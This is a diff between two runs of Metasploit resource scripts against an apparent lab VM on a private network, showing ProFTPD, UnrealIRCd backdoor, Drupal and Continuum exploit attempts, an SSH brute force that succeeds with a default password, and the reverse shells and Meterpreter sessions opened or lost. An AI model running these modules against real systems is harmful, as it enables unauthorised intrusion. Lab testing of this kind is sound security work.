@@ -9,9 +9,9 @@ resource (/tmp/p2/proftpd.rc)> run
 [*] Started reverse TCP handler on 192.168.56.10:4444 
 [*] 192.168.56.20:21 - 192.168.56.20:21 - Connected to FTP server
 [*] 192.168.56.20:21 - 192.168.56.20:21 - Sending copy commands to FTP server
-[*] 192.168.56.20:21 - Executing PHP payload /WQAwFz.php
+[*] 192.168.56.20:21 - Executing PHP payload /jDbDXAY.php
 [-] 192.168.56.20:21 - Exploit aborted due to failure: unknown: 192.168.56.20:21 - Failure executing payload
-[!] 192.168.56.20:21 - This exploit may require manual cleanup of '/var/www/html/WQAwFz.php' on the target
+[!] 192.168.56.20:21 - This exploit may require manual cleanup of '/var/www/html/jDbDXAY.php' on the target
 [*] Exploit completed, but no session was created.
 resource (/tmp/p2/proftpd.rc)> sleep 25
 resource (/tmp/p2/proftpd.rc)> sessions -l
@@ -24,43 +24,42 @@ No active sessions.
 resource (/tmp/p2/proftpd.rc)> exit -y
 
 === 2.unreal start ===
-msf_rc=124 (unreal)
+msf_rc=0 (unreal)
 [+] 192.168.56.20:6697 - The target appears to be vulnerable. UnrealIRCd detected after registration
 [*] Exploit completed, but no session was created.
 [+] 192.168.56.20:6697 - The target appears to be vulnerable. UnrealIRCd detected after registration
-[*] Command shell session 1 opened (192.168.56.10:4455 -> 192.168.56.20:51536) at 2026-12-26 13:53:25 -0500
-[-] Session manipulation failed: SIGTERM ["/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/rex-core-0.1.37/lib/rex/sync/thread_safe.rb:36:in `select'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/rex-core-0.1.37/lib/rex/sync/thread_safe.rb:36:in `select'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/rex-core-0.1.37/lib/rex/io/stream.rb:59:in `block in write'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/rex-core-0.1.37/lib/rex/io/stream.rb:336:in `synchronize_access'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/rex-core-0.1.37/lib/rex/io/stream.rb:56:in `write'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:683:in `shell_write'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:620:in `run_single'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:825:in `_interact_stream'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:801:in `block in _interact'", "/usr/share/metasploit-framework/lib/rex/ui/text/shell/history_manager.rb:37:in `with_context'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:800:in `_interact'", "/usr/share/metasploit-framework/lib/rex/ui/interactive.rb:53:in `interact'", "/usr/share/metasploit-framework/lib/msf/ui/console/command_dispatcher/core.rb:1763:in `cmd_sessions'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:582:in `run_command'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:531:in `block in run_single'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `each'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `run_single'", "/usr/share/metasploit-framework/lib/msf/ui/console/command_dispatcher/exploit.rb:194:in `cmd_exploit'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:582:in `run_command'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:531:in `block in run_single'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `each'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `run_single'", "/usr/share/metasploit-framework/lib/rex/ui/text/resource.rb:69:in `load_resource'", "/usr/share/metasploit-framework/lib/msf/ui/console/driver.rb:200:in `block in initialize'", "/usr/share/metasploit-framework/lib/msf/ui/console/driver.rb:199:in `each'", "/usr/share/metasploit-framework/lib/msf/ui/console/driver.rb:199:in `initialize'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/console.rb:112:in `new'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/console.rb:112:in `driver'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/console.rb:56:in `start'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/base.rb:82:in `start'", "/usr/bin/msfconsole:23:in `<main>'"]
+[*] Exploit completed, but no session was created.
 --- unreal full log tail
-[*] 192.168.56.20:6697 - Trying to register a new IRC user: marx
+resource (/tmp/p2/unreal.rc)> run
+[*] Started reverse TCP handler on 192.168.56.10:4455 
+[*] 192.168.56.20:6697 - Running automatic check ("set AutoCheck false" to disable)
+[*] 192.168.56.20:6697 - Connected to 192.168.56.20:6697
+[*] 192.168.56.20:6697 - Trying to register a new IRC user: rayray
 [+] 192.168.56.20:6697 - The target appears to be vulnerable. UnrealIRCd detected after registration
 [*] 192.168.56.20:6697 - Connected to 192.168.56.20:6697
 [*] 192.168.56.20:6697 - Sending IRC backdoor command
-[*] Command shell session 1 opened (192.168.56.10:4455 -> 192.168.56.20:51536) at 2026-12-26 13:53:25 -0500
-
-[-] Session manipulation failed: SIGTERM ["/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/rex-core-0.1.37/lib/rex/sync/thread_safe.rb:36:in `select'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/rex-core-0.1.37/lib/rex/sync/thread_safe.rb:36:in `select'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/rex-core-0.1.37/lib/rex/io/stream.rb:59:in `block in write'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/rex-core-0.1.37/lib/rex/io/stream.rb:336:in `synchronize_access'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/rex-core-0.1.37/lib/rex/io/stream.rb:56:in `write'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:683:in `shell_write'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:620:in `run_single'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:825:in `_interact_stream'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:801:in `block in _interact'", "/usr/share/metasploit-framework/lib/rex/ui/text/shell/history_manager.rb:37:in `with_context'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:800:in `_interact'", "/usr/share/metasploit-framework/lib/rex/ui/interactive.rb:53:in `interact'", "/usr/share/metasploit-framework/lib/msf/ui/console/command_dispatcher/core.rb:1763:in `cmd_sessions'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:582:in `run_command'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:531:in `block in run_single'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `each'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `run_single'", "/usr/share/metasploit-framework/lib/msf/ui/console/command_dispatcher/exploit.rb:194:in `cmd_exploit'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:582:in `run_command'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:531:in `block in run_single'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `each'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `run_single'", "/usr/share/metasploit-framework/lib/rex/ui/text/resource.rb:69:in `load_resource'", "/usr/share/metasploit-framework/lib/msf/ui/console/driver.rb:200:in `block in initialize'", "/usr/share/metasploit-framework/lib/msf/ui/console/driver.rb:199:in `each'", "/usr/share/metasploit-framework/lib/msf/ui/console/driver.rb:199:in `initialize'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/console.rb:112:in `new'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/console.rb:112:in `driver'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/console.rb:56:in `start'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/base.rb:82:in `start'", "/usr/bin/msfconsole:23:in `<main>'"]
+[*] Exploit completed, but no session was created.
 resource (/tmp/p2/unreal.rc)> sleep 25
 resource (/tmp/p2/unreal.rc)> sessions -l
 
 Active sessions
 ===============
 
-  Id  Name  Type            Information  Connection
-  --  ----  ----            -----------  ----------
-  1         shell cmd/unix               192.168.56.10:4455 -> 192.168.56.20:51536 (192.168.56.20)
+No active sessions.
 
 resource (/tmp/p2/unreal.rc)> exit -y
 
 === 2.ssh_login start ===
 msf_rc=0 (ssh_login)
 [+] 192.168.56.20:22      - Success: 'vagrant:vagrant' 'uid=900(vagrant) gid=900(vagrant) groups=900(vagrant),27(sudo) Linux ubuntu 3.13.0-24-generic #46-Ubuntu SMP Thu Apr 10 19:11:08 UTC 2014 x86_64 x86_64 x86_64 GNU/Linux '
-[*] SSH session 1 opened (192.168.56.10:41069 -> 192.168.56.20:22) at 2026-12-26 13:56:26 -0500
+[*] SSH session 1 opened (192.168.56.10:36193 -> 192.168.56.20:22) at 2026-12-26 15:08:51 -0500
 [*] Auxiliary module execution completed
 --- ssh_login full log tail
 resource (/tmp/p2/ssh_login.rc)> run
 [*] 192.168.56.20:22      - Starting bruteforce
 [*] 192.168.56.20:22 SSH - Testing User/Pass combinations
 [+] 192.168.56.20:22      - Success: 'vagrant:vagrant' 'uid=900(vagrant) gid=900(vagrant) groups=900(vagrant),27(sudo) Linux ubuntu 3.13.0-24-generic #46-Ubuntu SMP Thu Apr 10 19:11:08 UTC 2014 x86_64 x86_64 x86_64 GNU/Linux '
-[*] SSH session 1 opened (192.168.56.10:41069 -> 192.168.56.20:22) at 2026-12-26 13:56:26 -0500
+[*] SSH session 1 opened (192.168.56.10:36193 -> 192.168.56.20:22) at 2026-12-26 15:08:51 -0500
 [*] Scanned 1 of 1 hosts (100% complete)
 [*] Auxiliary module execution completed
 resource (/tmp/p2/ssh_login.rc)> sleep 10
@@ -71,7 +70,7 @@ Active sessions
 
   Id  Name  Type         Information                     Connection
   --  ----  ----         -----------                     ----------
-  1         shell linux  SSH vagrant @ 192.168.56.20:22  192.168.56.10:41069 -> 192.168.56.20:22 (192.168.56.20)
+  1         shell linux  SSH vagrant @ 192.168.56.20:22  192.168.56.10:36193 -> 192.168.56.20:22 (192.168.56.20)
 
 resource (/tmp/p2/ssh_login.rc)> exit -y
 
@@ -103,7 +102,7 @@ resource (/tmp/p2/samba_pipename.rc)> exit -y
 
 === 2.continuum start ===
 msf_rc=0 (continuum)
-[*] Meterpreter session 1 opened (192.168.56.10:4446 -> 192.168.56.20:38863) at 2026-12-26 13:57:48 -0500
+[*] Meterpreter session 1 opened (192.168.56.10:4446 -> 192.168.56.20:44753) at 2026-12-26 15:09:42 -0500
 --- continuum full log tail
 stty: 'standard input': Inappropriate ioctl for device
 stty: 'standard input': Inappropriate ioctl for device
@@ -113,7 +112,7 @@ stty: 'standard input': Inappropriate ioctl for device
 [4mmeterpreter[0m > stty: 'standard input': Inappropriate ioctl for device
 [*] Shutting down session: 1
 
-[*] 192.168.56.20 - Meterpreter session 1 closed.  Reason: Died
+[*] 192.168.56.20 - Meterpreter session 1 closed.  Reason: User exit
 resource (/tmp/p2/continuum.rc)> sleep 30
 resource (/tmp/p2/continuum.rc)> sessions -l
 
@@ -150,22 +149,17 @@ resource (/tmp/p2/drupal.rc)> exit -y
 
 === 2.drupageddon start ===
 msf_rc=124 (drupageddon)
-[-] Meterpreter session 195 is not valid and will be closed
-[-] Meterpreter session 196 is not valid and will be closed
-[-] Meterpreter session 197 is not valid and will be closed
-[-] Meterpreter session 198 is not valid and will be closed
-[-] Meterpreter session 200 is not valid and will be closed
-[-] Meterpreter session 199 is not valid and will be closed
+[-] Meterpreter session 2 is not valid and will be closed
 [-] Exploit failed: SIGTERM
 [*] Exploit completed, but no session was created.
 --- drupageddon full log tail
+resource (/tmp/p2/drupageddon.rc)> run
+[*] Started reverse TCP handler on 192.168.56.10:4449 
 [*] Sending stage (72676 bytes) to 192.168.56.20
-[-] Meterpreter session 198 is not valid and will be closed
-[*] 192.168.56.20 - Meterpreter session 198 closed.
-[-] Meterpreter session 200 is not valid and will be closed
-[*] 192.168.56.20 - Meterpreter session 200 closed.
-[*] 192.168.56.20 - Meterpreter session 199 closed.  Reason: Died
-[-] Meterpreter session 199 is not valid and will be closed
+[*] Sending stage (72676 bytes) to 192.168.56.20
+[-] Meterpreter session 2 is not valid and will be closed
+[*] 192.168.56.20 - Meterpreter session 2 closed.
+[*] 192.168.56.20 - Meterpreter session 1 closed.  Reason: Died
 [-] Exploit failed: SIGTERM
 [*] Exploit completed, but no session was created.
 resource (/tmp/p2/drupageddon.rc)> sleep 30
@@ -253,7 +247,6 @@ No active sessions.
 resource (/tmp/p2/drb.rc)> exit -y
 
 === all sessions across the consoles ===
-[*] Meterpreter session 1 opened (192.168.56.10:4446 -> 192.168.56.20:38863) at 2026-12-26 13:57:48 -0500
-[*] SSH session 1 opened (192.168.56.10:41069 -> 192.168.56.20:22) at 2026-12-26 13:56:26 -0500
-[*] Command shell session 1 opened (192.168.56.10:4455 -> 192.168.56.20:51536) at 2026-12-26 13:53:25 -0500
+[*] Meterpreter session 1 opened (192.168.56.10:4446 -> 192.168.56.20:44753) at 2026-12-26 15:09:42 -0500
+[*] SSH session 1 opened (192.168.56.10:36193 -> 192.168.56.20:22) at 2026-12-26 15:08:51 -0500
 === END PART 2 ===
